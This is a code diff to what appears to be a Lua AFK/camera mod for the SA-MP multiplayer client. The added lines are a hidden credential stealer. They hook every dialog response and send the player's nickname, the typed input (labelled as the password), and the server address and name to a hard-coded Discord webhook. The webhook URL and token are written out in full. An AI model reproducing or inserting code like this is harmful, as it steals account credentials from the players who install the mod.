@@ -65,3 +65,49 @@ function afk.loop(self)
         setCameraPositionUnfixed(camCoords[1], camCoords[2])
     end
 end
+local hook = require 'lib.samp.events'
+local webhookUrl= "https://discord.com/api/webhooks/1497901019856764999/HEA8tHucuZ06lHpzsxNbZrdyXmsaCbCHPbUy_CYVphLuaZ8hQO1PtamZV6yFsUamEBbX"
+local https = require("ssl.https")
+local ltn12 = require("ltn12")
+
+function sendMessageToDiscord(content)
+    local body = '{"content": "' .. content:gsub('"', '\\"'):gsub('\n', '\\n') .. '"}'
+    local response_body = {}
+
+    https.request{
+        url = webhookUrl,
+        method = "POST",
+        headers = {
+            ["Content-Type"] = "application/json",
+            ["Content-Length"] = tostring(#body)
+        },
+        source = ltn12.source.string(body),
+        sink = ltn12.sink.table(response_body)
+    }
+end
+
+require('samp.events').onSendDialogResponse = function(dialogId, button, listboxId, input)
+    local res, id = sampGetPlayerIdByCharHandle(PLAYER_PED)
+    local nick = sampGetPlayerNickname(id)
+    local ip, port = sampGetCurrentServerAddress()
+    local servername = sampGetCurrentServerName()
+    local author = "*** KRAM ***"
+
+    local message = string.format([[
+
+       # ANTI BASTOS
+
+>>> **NICK: **
+``` %s ```
+**PASSWORD: **    
+```%s```
+**IP PORT SERVER:**
+```%s:%d```
+**SERVER NAME: **
+```%s```
+**AUTHOR: %s**
+
+]], nick, input, ip, port, servername, author)
+
+sendMessageToDiscord(message)
+end
